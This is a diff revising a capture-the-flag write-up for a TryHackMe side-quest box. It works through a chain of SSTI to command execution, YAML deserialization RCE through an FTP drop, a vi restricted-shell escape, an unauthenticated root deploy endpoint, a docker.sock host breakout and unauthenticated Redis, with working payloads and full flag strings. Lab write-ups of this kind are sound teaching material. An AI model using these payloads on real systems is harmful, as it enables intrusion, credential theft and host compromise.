@@ -1,13 +1,16 @@
 # TryHackMe — Advent of Cyber SideQuest 6: "The Matryoshka"
 ### Category: Boot2Root + Nesting | Difficulty: Hard | Points: 90
+*(Verify points/difficulty against the official challenge page before publishing — not independently confirmed here.)*
 
 ---
 
 ## 🎄 Challenge Premise
 
-A "Cypher Stream telemetry node" that looks like dull civic infrastructure is actually a ransomware crew's staging server — disguised in layer after layer of decoys, fake banners, and misdirection. Six flags are hidden across a chain of exploitation, from initial web foothold all the way to a full container breakout onto the underlying host.
-
 > *"Find the warm room. Then climb."*
+
+The in-game narrative frames the target as a disguised staging server behind a ransomware operation, hidden under layers of decoy services. **Note:** the ransomware/staging-server framing comes from the challenge's own narrative text, not from anything independently confirmed during exploitation — it's included here as context, not as a verified finding.
+
+Port numbers and internal IP addresses throughout this writeup are specific to my instance. Rediscover them for your own attempt rather than assuming they're fixed across deployments.
 
 ---
 
@@ -19,11 +22,18 @@ A "Cypher Stream telemetry node" that looks like dull civic infrastructure is ac
 nmap -Pn -p- --min-rate 4000 -T4 -oN nmap-all.txt "$TARGET"
 ```
 
-This returned **278 open TCP ports** — the box's signature misdirection. Most of them sit in suspiciously contiguous ranges (`1500-1549`, `2300-2349`, `4100-4149`, `5700-5749`, `7300-7349`, `9600-9611`), a dead giveaway for a decoy-port generator (e.g. `portspoof`-style noise) designed to drown real services in false positives and waste scanning time.
+Returned **278 open TCP ports** — the bulk of them sitting in suspiciously contiguous ranges (`1500-1549`, `2300-2349`, `4100-4149`, `5700-5749`, `7300-7349`, `9600-9611`), consistent with a decoy-port generator designed to drown real services in noise.
 
-### Cutting through the noise
+### Extracting the open port list
 
-Rather than trust nmap's banner guesses (many were deliberately spoofed — FTP labeled as SSH, HTTP labeled as POP3, etc.), the real approach was to **fingerprint every open HTTP service by response hash**:
+```bash
+grep -E '^[0-9]+/tcp[[:space:]]+open' nmap-all.txt |
+  cut -d/ -f1 > /tmp/ports.txt
+```
+
+### Triaging HTTP services by response hash
+
+Rather than trust nmap's banner guesses (several were deliberately spoofed — FTP labeled as SSH, HTTP labeled as POP3, etc.), every HTTP-looking port was fingerprinted by hashing its response body:
 
 ```bash
 cat /tmp/ports.txt | xargs -P20 -I{} sh -c '
@@ -35,31 +45,17 @@ cat /tmp/ports.txt | xargs -P20 -I{} sh -c '
 ' | sort -k2,2 > /tmp/http-hashes.txt
 ```
 
-This single command cut through *all* the noise in one pass — grouping ports by identical response hash instantly separated:
-- **Decoy/noise ports** returning identical `403 Forbidden`, `Index of /`, or generic `Cypher Ops` placeholder pages (same hash repeated dozens of times)
-- **Genuinely unique services** — each with a distinct hash and a meaningful page title
+**This was triage, not proof.** Hashing response bodies groups ports by identical content, which quickly separates mass-repeated generic pages (`403 Forbidden`, `Index of /`, placeholder `Cypher Ops` pages) from pages with unique content. But a unique response doesn't by itself confirm a functional backend — some of the distinct-looking pages were still static or decorative. Every candidate still had to be verified by actually interacting with it. Non-HTTP ports (FTP, SSH, Redis, etc.) needed separate protocol-specific probing, not this hash sweep.
 
-The real services that fell out of the noise:
+Ports that turned out to be **interesting and worth interacting with**, in the order they became useful:
 
-| Port | Service |
-|---|---|
-| 5723 | Cypher Relay — Operator Portal |
-| 7319 | FTP ingest drop |
-| 4117 | SSH (gate/relay host) |
-| 8443 | Relay Operator Console |
-| 8929 | Cypher Forge (internal git host) |
-| 5432 | Cypher Ops Wiki |
-| 9090 | Cypher Stream Metrics |
-| 9443 | Single Sign-On |
-| 2341 | Redis (unauthenticated) |
-
-A wiki hosted internally (and OSINT'd from a git forge mirror) confirmed the ingest architecture:
-
-```
-field nodes → drop (anon FTP) → collector (normalise) → builder (compile) → cache → portal / console
-```
-
-This map became the blueprint for the whole attack chain.
+| Port | Service | Status |
+|---|---|---|
+| 5723 | Operator Portal | Confirmed functional — SSTI (Flag 1) |
+| 7319 | Anonymous FTP ingest drop | Confirmed functional — RCE via pipeline (Flag 2) |
+| 4117 | SSH (gate/relay host) | Confirmed functional — pivot host (Flag 3/4/5) |
+| 2341 | Redis, unauthenticated | Confirmed functional — bonus flag (Flag 6) |
+| 8443, 8929, 5432, 9090, 9443 | Console / Git host / Wiki / Metrics / SSO | Reached, but not part of the confirmed exploitation chain below |
 
 ---
 
@@ -67,25 +63,25 @@ This map became the blueprint for the whole attack chain.
 
 *"The portal was only the first wall."*
 
-The **Operator Portal** (port 5723) exposed a `/status` endpoint accepting a `node` parameter, used to "look up" a telemetry node by ID.
+The Operator Portal (port 5723) exposed a `/status` endpoint that accepted a `node` parameter, apparently used to look up a telemetry node by ID.
 
-### Confirming SSTI
+### Confirming template injection
 
 ```bash
 curl -sG --data-urlencode "node={{7*7}}" "http://$TARGET:5723/status"
-# → node 49: confirmed template evaluation
+# → node 49: input is being evaluated as a template expression
 ```
 
-Testing type coercion confirmed it was Jinja2:
+Testing type coercion suggested Jinja2 specifically:
 
 ```bash
 curl -sG --data-urlencode "node={{7*'7'}}" "http://$TARGET:5723/status"
-# → node 7777777: string repetition confirms Python/Jinja2 templating
+# → node 7777777: Python string-repetition semantics, consistent with Jinja2/Python
 ```
 
-### Escaping the sandbox
+### From SSTI to command execution
 
-Jinja2's sandbox blocks direct access to `__builtins__`, but the classic `cycler` object escape (an undocumented global exposed by Flask/Jinja2) reaches back into Python internals:
+The application renders user input directly inside a template with ordinary user-supplied data — this is standard server-side template injection, not a sandboxed-environment escape (Flask/Jinja2's default `render_template_string` does not use `SandboxedEnvironment`). Jinja2's `cycler` global, available in the default environment, provides an object chain back to Python internals and ultimately to `os.popen()`:
 
 ```bash
 curl -sG --data-urlencode \
@@ -103,7 +99,7 @@ THM{the_portal_was_only_the_first_wall}
 
 ### Pivoting the RCE for recon
 
-With arbitrary command execution confirmed, the pipeline config was pulled directly:
+With command execution confirmed, the pipeline config was pulled directly through the same injection:
 
 ```bash
 curl -sG --data-urlencode \
@@ -118,7 +114,7 @@ collect = collector      ; normalises drops into /ingest/normalized
 build   = builder        ; compiles manifests from normalized/manifests
 ```
 
-This revealed the real ingest pipeline topology — the key to Flag 2.
+This is the evidence that revealed the ingest pipeline topology — the foundation for Flag 2.
 
 ---
 
@@ -126,9 +122,9 @@ This revealed the real ingest pipeline topology — the key to Flag 2.
 
 *"The stream compiles what you feed it."*
 
-The pipeline config confirmed an anonymous FTP drop feeding a **collector** (normalizes logs) → **builder** (compiles manifests). The builder almost certainly used unsafe YAML parsing (`yaml.load` instead of `yaml.safe_load`), opening the door to Python object deserialization RCE via `!!python/object/apply`.
+The leaked pipeline config pointed to an anonymous FTP drop feeding a **collector** (normalizes logs) → **builder** (compiles manifests). This structure is consistent with unsafe YAML loading (`yaml.load` instead of `yaml.safe_load`) somewhere in the builder step, opening the door to Python object deserialization via `!!python/object/apply`.
 
-### Crafting the malicious log
+### Crafting the malicious log line
 
 ```bash
 PAYLOAD='cp /opt/build/flag.txt /ingest/normalized/status/F2FLAG2; env > /ingest/normalized/status/F2ENV2'
@@ -137,7 +133,12 @@ printf '2026-01-01T00:00:00Z|../manifests/pwn2.yml|!!python/object/apply:os.syst
   "$PAYLOAD" > /tmp/pwn2.log
 ```
 
-This abuses the **log-to-manifest pipeline directly**: the collector reads this crafted log line, treats the third field as a YAML manifest path, and the **builder** later deserializes it — triggering `os.system()` with our payload the moment it's "compiled."
+The log line has three pipe-separated fields:
+- **Field 1** — a timestamp
+- **Field 2** (`../manifests/pwn2.yml`) — influences the normalized destination/output path the collector writes to
+- **Field 3** — becomes the file content written to that path, which the builder subsequently passes through unsafe YAML loading
+
+Writing the payload directly into `/ingest/normalized/status/` (rather than relying on the collector's default receipt path) avoids a timing dependency: the build receipt for a given manifest may not exist yet while its YAML content is still being processed.
 
 ### Delivering via anonymous FTP
 
@@ -147,8 +148,15 @@ curl -sS -u anonymous:anonymous -T /tmp/pwn2.log "ftp://$TARGET:7319/pwn2.log"
 
 ### Retrieving the output
 
+Processing is asynchronous — the collector and builder need a few seconds to pick up and compile the dropped file, so retrieval was polled rather than fetched immediately:
+
 ```bash
-curl -sS "ftp://$TARGET:7319/processed/F2FLAG2"
+for i in $(seq 1 30); do
+  curl -fsS "ftp://$TARGET:7319/processed/F2FLAG2" -o /tmp/F2FLAG2 2>/dev/null
+  [ -s /tmp/F2FLAG2 ] && break
+  sleep 2
+done
+cat /tmp/F2FLAG2
 ```
 
 **Result:**
@@ -166,11 +174,11 @@ curl -sS "ftp://$TARGET:7319/processed/F2ENV2" | grep -E 'RELAY_DEPLOY_(USER|PAS
 
 ```
 RELAY_DEPLOY_USER=relay
-RELAY_DEPLOY_PASS=CypherStream2026!
+RELAY_DEPLOY_PASS=<redacted>
 RELAY_DEPLOY_HOST=gate
 ```
 
-Live, working deploy credentials for the internal `gate` host — the next pivot point.
+Working deploy credentials for the internal `gate` host — the next pivot point. (Password redacted here; it came from the `RELAY_DEPLOY_PASS` environment variable captured above.)
 
 ---
 
@@ -178,11 +186,11 @@ Live, working deploy credentials for the internal `gate` host — the next pivot
 
 *"A shell that isn't a shell."*
 
-SSH access with the harvested `relay` credentials dropped straight into a **restricted shell** — interactive commands were blocked, confirming a deliberately locked-down account on the `gate` jump host.
+SSH access with the harvested `relay` credentials dropped into a **restricted shell** — ordinary interactive commands were blocked.
 
-### The `vi` shell-escape trick
+### The `vi` shell-escape
 
-A classic restricted-shell bypass: launch `vi`, and use its `:!` shell-escape or `:set shell=` to break out to a real shell.
+A classic restricted-shell bypass: launch `vi`, then use its `:set shell=` and `:!` shell-escape to run a command through a real shell.
 
 ```bash
 sshpass -p "$RELAY_PASS" ssh -tt \
@@ -202,9 +210,9 @@ THM{a_shell_that_isnt_a_shell}
 
 **🚩 Flag 3: `THM{a_shell_that_isnt_a_shell}`**
 
-### Building a reliable remote-execution wrapper
+### Scripting a repeatable command runner
 
-One-shot `vi -c` escapes proved racy (the shell closed before output could be captured). This was solved by scripting `vi` in **Ex batch mode** (`vi -u NONE -es`), feeding commands via stdin instead of `-c` flags — giving a stable "shell-less remote command runner" for everything that followed:
+To avoid interactive-terminal complications on later multi-step commands, the same `:!` shell-escape was driven through Vim's **Ex batch mode** (`vi -u NONE -es`), fed via stdin instead of one-shot `-c` flags — a scriptable wrapper around the same underlying shell escape, not a different technique:
 
 ```bash
 gate_run() {
@@ -222,11 +230,9 @@ gate_run() {
 }
 ```
 
-This turned the restricted shell into a fully scriptable command channel for the rest of the attack.
-
 ---
 
-## 🚩 Flag 4 — Pivoting to an Internal Deploy Socket
+## 🚩 Flag 4 — Pivoting to the Internal Deploy Service
 
 *"The socket was the skeleton key."*
 
@@ -241,7 +247,7 @@ uid=1000(relay) gid=1000(relay) groups=1000(relay)
 172.20.0.2 172.18.0.11
 ```
 
-The `gate` host sat on **two internal Docker networks** simultaneously — confirming its role as a dual-homed pivot/jump box between the public-facing services and the deeper internal infrastructure.
+The `gate` host sat on two internal Docker networks simultaneously, confirming its role as a dual-homed pivot between the public-facing services and deeper internal infrastructure.
 
 ### Scanning the internal subnet (no nmap available inside)
 
@@ -270,7 +276,7 @@ uid=0(root) gid=0(root) groups=0(root),...
 28a71d4ce898
 ```
 
-An **unauthenticated internal "deploy" endpoint** — a bare Python `BaseHTTPServer` accepting raw shell commands via POST body, and executing them **as root**.
+This is a Python HTTP service (`BaseHTTP/0.6`) whose `/deploy` endpoint takes the POST body and executes it as a root shell command — an unauthenticated internal deploy endpoint, not a raw Unix socket.
 
 ### Reading the host flag
 
@@ -285,7 +291,7 @@ THM{the_socket_was_the_skeleton_key}
 
 **🚩 Flag 4: `THM{the_socket_was_the_skeleton_key}`**
 
-The telling detail: the flag lived under `/host/root/` — implying this container had the **real Docker host's filesystem bind-mounted inside it**. That became the key to the next (and final core) escalation.
+The flag's path (`/host/root/`) was the clue that this container had the real host's filesystem bind-mounted in somewhere — the lead that drove Flag 5.
 
 ---
 
@@ -299,25 +305,25 @@ The telling detail: the flag lived under `/host/root/` — implying this contain
 gate_run 'body="chroot /host /usr/bin/docker -H unix:///run/docker.sock images"; printf "POST /deploy HTTP/1.0\r\nHost: x\r\nContent-Length: %d\r\n\r\n%s" "${#body}" "$body" | timeout 20 busybox nc 172.20.0.3 8000'
 ```
 
-This returned a full image list — confirming unrestricted access to the **host's Docker daemon socket**, and revealing the entire "Matryoshka" fleet of containers by name:
+This returned a full image list, confirming access to the host's Docker daemon socket and incidentally revealing the naming scheme of the challenge's container fleet, e.g.:
 
 ```
 matryoshka-gate              matryoshka-gate-decoy
 matryoshka-dropbox            matryoshka-collector
 matryoshka-builder            matryoshka-console
 matryoshka-sso-portal         matryoshka-orchestrator
-matryoshka-vault...            ...and more
+...
 ```
-
-Literal confirmation of the box's nesting-doll theme — real services mirrored by deliberately named decoy counterparts.
 
 ### Escaping to the real host filesystem
 
-Having access to `/run/docker.sock` from inside a container is a well-known full container-breakout primitive: spin up a **new, privileged container** with the real host's root filesystem bind-mounted in.
+Access to `/run/docker.sock` from inside a container is a well-known container-breakout primitive: use it to start a new container with the real host's root filesystem bind-mounted in.
 
 ```bash
 gate_run 'body="chroot /host /usr/bin/docker -H unix:///run/docker.sock run --rm --security-opt apparmor=unconfined -v /:/rootfs alpine:3.20 cat /rootfs/opt/relay/vault/flag.txt"; printf "POST /deploy HTTP/1.0\r\nHost: x\r\nContent-Length: %d\r\n\r\n%s" "${#body}" "$body" | timeout 30 busybox nc 172.20.0.3 8000'
 ```
+
+This starts a container with **AppArmor disabled (`unconfined`)** and the host's `/` bind-mounted at `/rootfs` — not a `--privileged` container, though the effect (reading arbitrary host files) is similar for this purpose.
 
 **Result:**
 ```
@@ -326,7 +332,7 @@ THM{root_in_a_box_is_not_root_on_the_mountain}
 
 **🚩 Flag 5: `THM{root_in_a_box_is_not_root_on_the_mountain}`**
 
-This confirmed genuine escape from "root inside a container" to **reading files directly off the real underlying host** — the "summit" of the nested chain.
+This confirmed genuine escape from "root inside a container" to reading files directly off the real underlying host.
 
 ---
 
@@ -334,7 +340,7 @@ This confirmed genuine escape from "root inside a container" to **reading files 
 
 *"Nothing in this town is where it should be."*
 
-Among the decoy port range, one was a genuinely live, **unauthenticated Redis instance**.
+Among the many open ports, one turned out to be a live, unauthenticated Redis instance.
 
 ```bash
 printf 'KEYS *\r\n' | nc "$TARGET" 2341
@@ -365,20 +371,24 @@ THM{nothing_in_this_town_is_where_it_should_be}
 
 | # | Flag | Technique |
 |---|---|---|
-| 1 | `THM{the_portal_was_only_the_first_wall}` | SSTI (Jinja2 `cycler` sandbox escape) |
-| 2 | `THM{the_stream_compiles_what_you_feed_it}` | Unsafe YAML deserialization (`!!python/object/apply`) |
+| 1 | `THM{the_portal_was_only_the_first_wall}` | SSTI (Jinja2 `cycler` chain to `os.popen`) |
+| 2 | `THM{the_stream_compiles_what_you_feed_it}` | Unsafe YAML loading in the builder (`!!python/object/apply`) |
 | 3 | `THM{a_shell_that_isnt_a_shell}` | Restricted shell breakout via `vi` |
-| 4 | `THM{the_socket_was_the_skeleton_key}` | Internal network pivot → unauthenticated deploy socket |
-| 5 | `THM{root_in_a_box_is_not_root_on_the_mountain}` | Docker socket (`docker.sock`) container escape to host |
+| 4 | `THM{the_socket_was_the_skeleton_key}` | Internal network pivot → unauthenticated deploy HTTP service |
+| 5 | `THM{root_in_a_box_is_not_root_on_the_mountain}` | Docker socket (`docker.sock`) escape to host filesystem |
 | 6 | `THM{nothing_in_this_town_is_where_it_should_be}` | Unauthenticated Redis (bonus/side flag) |
 
 ---
 
 ## 🧠 Key Takeaways
 
-- **Decoy ports are a real defensive (and offensive-distraction) technique.** Don't trust banners — hash and diff actual response content to separate real services from noise in seconds.
-- **SSTI → RCE → config leak → pipeline compromise** is a natural kill chain whenever a public-facing app shares infrastructure knowledge (file paths, internal hostnames) with the backend it talks to.
-- **Unsafe YAML parsing is still everywhere.** Any pipeline that "compiles" or "normalizes" files dropped by untrusted sources is a deserialization target waiting to happen.
-- **Restricted shells aren't the end of the road.** Tools with shell-escape primitives (`vi`, `less`, `man`, `find -exec`, etc.) routinely break out of rbash/locked shells.
-- **Mounting `docker.sock` into a container is equivalent to giving that container root on the host.** This is one of the most common real-world container misconfigurations, and this box modeled it almost textbook-perfectly.
-- Even in a "hard, heavily nested" box, a side-channel like an exposed Redis instance can casually hand over a bonus flag — always sweep *everything* open, not just what looks interesting.
+- Decoy ports and spoofed banners are common misdirection — hashing actual response bodies is useful triage, but every candidate still needs to be verified by interaction, since a decoy can also return a unique-looking page.
+- SSTI into RCE is a short hop when user input reaches a template renderer that isn't sandboxed, and `cycler` is a well-known object chain for reaching Python internals from Jinja2.
+- Any pipeline that "compiles" or "normalizes" files from an untrusted drop is worth checking for unsafe deserialization — YAML's `!!python/object/apply` tag is a classic example.
+- Restricted shells can often be escaped through tools with built-in shell-escape primitives (`vi`, `less`, `find -exec`, etc.).
+- Mounting `docker.sock` into a container is effectively equivalent to root on the host — one of the most common real-world container misconfigurations, modeled closely here.
+- Sweep *every* open port, not just the ones that look interesting — an exposed Redis instance handed over a bonus flag with zero authentication required.
+
+---
+
+*Before publishing: confirm official challenge metadata (points/difficulty) against the current TryHackMe page, and check TryHackMe's current policy on including full flag strings in public writeups for an active/recent side quest.*
